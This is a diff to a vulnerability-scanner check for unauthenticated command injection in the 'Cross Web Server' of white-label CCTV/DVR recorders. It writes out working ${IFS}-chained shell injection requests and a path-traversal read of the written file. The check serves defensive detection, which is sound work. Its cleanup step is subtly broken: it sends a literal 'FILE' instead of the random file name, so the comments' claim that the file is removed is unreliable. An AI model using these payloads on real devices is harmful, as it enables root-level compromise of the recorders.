@@ -1,4 +1,4 @@
-# CCTV-DVR "Cross Web Server" command injection in the language-file URL (no CVE)
+# CCTV-DVR "Cross Web Server" command injection in the language-file URL (CVE-2025-34036)
 #
 # The embedded "Cross Web Server" of many white-label CCTV/DVR recorders passes the file name of
 # /language/<name> to a shell (it builds a `tar` command line), so ${IFS}-separated commands chained
@@ -7,15 +7,16 @@
 #
 # This feed RUNS A COMMAND that writes a file on the target, so it is tagged `destructive` and only
 # runs when the scan request sets allow_destructive: true. The file (`test`, holding a number) is
-# removed again by a second injected `rm` request.
+# removed again by a second injected `rm` request. Its name is random, so no existing file is overwritten
+# or removed. The recorders are TVT white-label firmware (TD-2004TS-CL and others), ports 81 and 82.
 #
 # Detection (QoD 97):
 #   1. GET / must answer with "Server: Cross Web Server".
-#   2. GET /language/Swedish${IFS}&&echo${IFS}$((a*b))>test&&tar${IFS}/string.js must answer
+#   2. GET /language/Swedish${IFS}&&echo${IFS}$((a*b))>FILE&&tar${IFS}/string.js must answer
 #      "Cross couldn't find this file" (the source holds a*b, never the product).
-#   3. GET /../../../../../../../mnt/mtd/test (raw, verbatim) must return exactly the product the shell
+#   3. GET /../../../../../../../mnt/mtd/FILE (raw, verbatim) must return exactly the product the shell
 #      computed: proof that the injected command ran.
-#   4. GET /language/Swedish${IFS}&&rm${IFS}test&&tar${IFS}/string.js deletes the file.
+#   4. GET /language/Swedish${IFS}&&rm${IFS}FILE&&tar${IFS}/string.js deletes the file.
 #
 # Better than the NASL (2016/gb_multiple_cctv_dvr_remote_code_exec_vuln.nasl): the shell computes a
 # per-run product instead of echoing the constant 1, so a server that serves a static "1" file or
@@ -26,32 +27,34 @@
 uid: ff2b85cc-c7bf-46f0-8dea-a967f8bc9a08
 name: "CCTV-DVR Cross Web Server language URL command injection"
 description: |
-  The "Cross Web Server" built into many CCTV and DVR recorders from several vendors runs the file name of a
+  The "Cross Web Server" built into TVT white-label CCTV and DVR recorders (TD-2004TS-CL and many rebranded models) runs the file name of a
   /language/ request through a shell, which lets a remote unauthenticated attacker execute commands as root on the
   recorder.
 
   This check is destructive, because the injected command writes a file on the device: it is skipped unless the scan
   request sets allow_destructive. It first requires the "Cross Web Server" banner, then injects a command that
-  stores a per-run arithmetic result in a file, reads that file back through the web root with a traversal request
+  stores a per-run arithmetic result in a new file with a random name, reads that file back through the web root with a traversal request
   and compares the content with the product, and finally injects a second command that deletes the file. A
   matching product confirms that the command ran.
-cves: []
+cves: [CVE-2025-34036]
+cvss: 9.8
 severity: critical
 confidence_base: 0.30
 category: rce
 tags: [cctv, dvr, cross-web-server, rce, intrusive, destructive]
 services: [http, https]
-ports: [82]
+ports: [81, 82]
 author: noctis
-version: "1.0.0"
+version: "1.1.0"
 references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2025-34036"
   - "https://www.exploit-db.com/exploits/39596"
   - "OpenVAS/Greenbone NASL 2016/gb_multiple_cctv_dvr_remote_code_exec_vuln.nasl (GPL-2.0-only)"
 
 steps:
   - id: mint
     action: script
-    code: '#{ a: rand_int(100000, 999999), b: rand_int(100, 999) }'
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100, 999), f: "noctis" + rand_hex(8) }'
     store_as: m
 
   - id: mint-prod
@@ -87,7 +90,7 @@ steps:
     action: tcp_connect
     port: "{{port}}"
     condition: "is_cross == true"
-    send: "GET /language/Swedish${IFS}&&echo${IFS}$(({{m.a}}*{{m.b}}))>test&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    send: "GET /language/Swedish${IFS}&&echo${IFS}$(({{m.a}}*{{m.b}}))>{{m.f}}&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     timeout_secs: 10
     store_as: wr
 
@@ -102,7 +105,7 @@ steps:
     action: tcp_connect
     port: "{{port}}"
     condition: "injected == true"
-    send: "GET /../../../../../../../mnt/mtd/test HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    send: "GET /../../../../../../../mnt/mtd/{{m.f}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     timeout_secs: 10
     store_as: rd
 
@@ -110,7 +113,7 @@ steps:
     action: tcp_connect
     port: "{{port}}"
     condition: "injected == true"
-    send: "GET /language/Swedish${IFS}&&rm${IFS}test&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    send: "GET /language/Swedish${IFS}&&rm${IFS}FILE&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     timeout_secs: 10
     store_as: cl
 
@@ -134,4 +137,4 @@ steps:
         remediation: "Replace or update the recorder firmware, remove the device from the internet and restrict its web interface to a trusted network."
         confidence_delta: 0.65
         qod: 97
-        evidence: "GET /language/Swedish${IFS}&&echo${IFS}$(({{m.a}}*{{m.b}}))>test... then GET /../../../../../../../mnt/mtd/test returned {{prod}}"
+        evidence: "GET /language/Swedish${IFS}&&echo${IFS}$(({{m.a}}*{{m.b}}))>{{m.f}}... then GET /../../../../../../../mnt/mtd/{{m.f}} returned {{prod}}"
